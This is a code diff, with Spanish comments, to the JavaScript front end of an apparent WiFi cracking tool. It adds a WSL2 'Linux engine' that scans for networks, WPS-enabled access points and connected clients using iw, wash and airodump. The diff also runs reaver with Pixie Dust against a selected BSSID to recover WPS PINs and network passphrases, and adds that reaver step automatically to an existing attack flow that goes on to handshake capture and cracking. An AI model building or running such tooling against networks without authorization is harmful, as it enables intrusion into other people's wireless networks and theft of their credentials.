@@ -5074,6 +5074,33 @@ window.simpleAttack = async function () {
         if (pixieRes && pixieRes.success) {
           window.flowResult && window.flowResult('🔑 WPS Pixie: ' + pixieRes.message + ' Se continúa con el handshake.');
         }
+        // Fase Linux automática: reaver en WSL2 con la antena RT73 (solo 2,4 GHz,
+        // que es lo que soporta esa radio). Config `linux.autoReaver` y
+        // `linux.reaverSeconds`. Si devuelve PSK/PIN se reporta tal cual.
+        const linuxCfg = (window._appConfig && window._appConfig.linux) || {};
+        if (!window._simpleStop && !wpsHadPin && !wpsCancelled && linuxCfg.autoReaver !== false && ch && ch <= 14) {
+          const lsecs = linuxCfg.reaverSeconds || 90;
+          try {
+            log('[linux] Fase Linux automática: reaver (Pixie) en WSL2, ' + lsecs + ' s…', 'info');
+            const lr = await window.__invoke('linux_reaver', { bssid, channel: ch, pin: null, pixie: true, seconds: lsecs });
+            if (lr && lr.psk) {
+              log('✅ Linux reaver: PSK ' + lr.psk, 'ok');
+              cracked = true;
+              hashFile = null;
+              window.flowResult && window.flowResult('✅ Linux reaver: PSK ' + lr.psk + (lr.pin ? ' (PIN ' + lr.pin + ')' : ''));
+              renderHero();
+              return;
+            }
+            if (lr && lr.pin) {
+              log('🔑 Linux reaver: PIN ' + lr.pin, 'ok');
+              window.flowResult && window.flowResult('🔑 Linux reaver: PIN ' + lr.pin + ' (sin PSK de red)');
+            } else {
+              log('[linux] ' + ((lr && lr.message) || 'sin resultado'), 'info');
+            }
+          } catch (e) {
+            log('[linux] ' + e, 'warn');
+          }
+        }
         log('[WPS] WPS nativo no obtuvo PSK; se continúa con la captura/crack normal.', 'info');
       }
       if (attackMode === 'wps') {
@@ -6773,6 +6800,129 @@ window.aicWpsCancel = async function () {
     return !!ok;
   } catch (e) {
     log('[wps] cancelar: ' + e, 'error');
+    return false;
+  }
+};
+
+// ── Motor Linux (WSL2 «uifipill-wps»): WiFi USB real en Linux ─────────────
+// Redes (iw), WPS (wash) y clientes (airodump) se ejecutan en la distro
+// headless y se fusionan con la tabla principal y la columna WPS de la app.
+function linuxOut(msg) {
+  const el = $('linux-out');
+  if (el) el.textContent = msg || '';
+}
+function linuxSetStatus(msg) {
+  const el = $('linux-status');
+  if (el) el.textContent = msg;
+}
+window.linuxEngineStatus = async function () {
+  linuxSetStatus('Comprobando motor Linux…');
+  try {
+    const r = await window.__invoke('linux_engine_status');
+    linuxSetStatus((r && r.message) || 'sin respuesta');
+    log('[linux] ' + ((r && r.message) || 'sin respuesta'), (r && r.ready) ? 'ok' : 'warn');
+    return !!(r && r.ready);
+  } catch (e) {
+    linuxSetStatus('Error: ' + e);
+    log('[linux] ' + e, 'error');
+    return false;
+  }
+};
+window.linuxScanNetworks = async function () {
+  linuxSetStatus('Escaneando redes con Linux (iw)…');
+  try {
+    const r = await window.__invoke('linux_scan_networks');
+    linuxSetStatus((r && r.message) || 'sin respuesta');
+    log('[linux] ' + ((r && r.message) || 'sin respuesta'), (r && r.success) ? 'ok' : 'warn');
+    const nets = (r && r.networks) || [];
+    if (nets.length) {
+      const by = new Map((lastNets || []).map(x => [String(x.bssid || '').toUpperCase(), x]));
+      nets.forEach(n => {
+        const k = String(n.bssid || '').toUpperCase();
+        if (!k) return;
+        const prev = by.get(k) || {};
+        by.set(k, {
+          ...prev,
+          ssid: n.ssid || prev.ssid || '(oculta)',
+          bssid: k,
+          channel: n.channel || prev.channel,
+          signal: (n.signal != null && n.signal !== 0) ? n.signal : prev.signal,
+          security: n.security || prev.security || '',
+          source: 'linux',
+        });
+      });
+      lastNets = [...by.values()].sort((a, b) => (b.signal || -999) - (a.signal || -999));
+      syncTargetList();
+      renderRowsKeepSelection(lastNets);
+      log('[linux] ' + nets.length + ' red(es) fusionadas en la tabla principal.', 'ok');
+    }
+    linuxOut((r && r.output) || '');
+    return !!(r && r.success);
+  } catch (e) {
+    linuxSetStatus('Error: ' + e);
+    log('[linux] ' + e, 'error');
+    return false;
+  }
+};
+window.linuxWpsScan = async function () {
+  const secs = parseInt((($('linux-secs') || {}).value), 10) || 20;
+  linuxSetStatus('Escuchando WPS con wash (' + secs + ' s)…');
+  try {
+    const r = await window.__invoke('linux_wps_scan', { seconds: secs });
+    linuxSetStatus((r && r.message) || 'sin respuesta');
+    log('[linux] ' + ((r && r.message) || 'sin respuesta'), (r && r.success) ? 'ok' : 'warn');
+    const wps = (r && r.wps) || [];
+    if (wps.length) {
+      mergeWpsEntries(wps.map(w => ({ ...w, ssid: w.essid })));
+      renderRowsKeepSelection(lastNets);
+      wps.slice(0, 15).forEach(w => log('[linux][wps] ' + (w.essid || w.bssid) + ' (' + w.bssid + ') · WPS ' + (w.wps_version || '?') + (w.wps_locked ? ' · LOCKED' : ' · abierta') + (w.vendor ? ' · ' + w.vendor : ''), w.wps_locked ? 'info' : 'ok'));
+    }
+    linuxOut((r && r.output) || '');
+    return !!(r && r.success);
+  } catch (e) {
+    linuxSetStatus('Error: ' + e);
+    log('[linux] ' + e, 'error');
+    return false;
+  }
+};
+window.linuxClientsScan = async function () {
+  const secs = parseInt((($('linux-secs') || {}).value), 10) || 20;
+  const ch = (typeof selectedChannel === 'function' ? selectedChannel() : 0) || 0;
+  linuxSetStatus('Escuchando clientes con airodump (' + secs + ' s, canal ' + (ch || 'auto') + ')…');
+  try {
+    const r = await window.__invoke('linux_clients_scan', { channel: ch, seconds: secs });
+    linuxSetStatus((r && r.message) || 'sin respuesta');
+    log('[linux] ' + ((r && r.message) || 'sin respuesta'), (r && r.success) ? 'ok' : 'warn');
+    ((r && r.clients) || []).slice(0, 20).forEach(c => log('[linux] cliente ' + c.mac + ' en ' + (c.bssid || '?') + ' · ' + c.frames + ' tramas · ' + c.signal + ' dBm', 'info'));
+    linuxOut((r && r.output) || '');
+    return !!(r && r.success);
+  } catch (e) {
+    linuxSetStatus('Error: ' + e);
+    log('[linux] ' + e, 'error');
+    return false;
+  }
+};
+
+window.linuxReaverAttack = async function () {
+  const bssid = (typeof getSelectedBssid === 'function' ? getSelectedBssid() : '') || (($('aic-bssid') || {}).value || '').trim();
+  if (!bssid) { linuxSetStatus('Selecciona una red primero (Escanear).'); return false; }
+  const ch = (typeof selectedChannel === 'function' ? selectedChannel() : 0) || 0;
+  const pin = (($('linux-reaver-pin') || {}).value || '').trim();
+  const pixie = !!($('linux-reaver-pixie') || {}).checked;
+  const secs = parseInt((($('linux-reaver-secs') || {}).value), 10) || 90;
+  linuxSetStatus('reaver en curso (' + secs + ' s' + (pixie ? ', Pixie' : '') + ') contra ' + bssid + '…');
+  log('[linux] reaver ' + bssid + ' canal ' + (ch || 'auto') + ' ' + secs + 's' + (pixie ? ' -K 1' : '') + (pin ? ' PIN ' + pin.replace(/\d/g, '*') : ''), 'warn');
+  try {
+    const r = await window.__invoke('linux_reaver', { bssid, channel: ch, pin: pin || null, pixie, seconds: secs });
+    linuxSetStatus((r && r.message) || 'sin respuesta');
+    log('[linux] ' + ((r && r.message) || 'sin respuesta'), (r && r.success) ? 'ok' : 'warn');
+    if (r && r.pin) log('[linux] PIN: ' + r.pin, 'ok');
+    if (r && r.psk) log('[linux] PSK: ' + r.psk, 'ok');
+    linuxOut((r && r.output) || '');
+    return !!(r && r.success);
+  } catch (e) {
+    linuxSetStatus('Error: ' + e);
+    log('[linux] ' + e, 'error');
     return false;
   }
 };
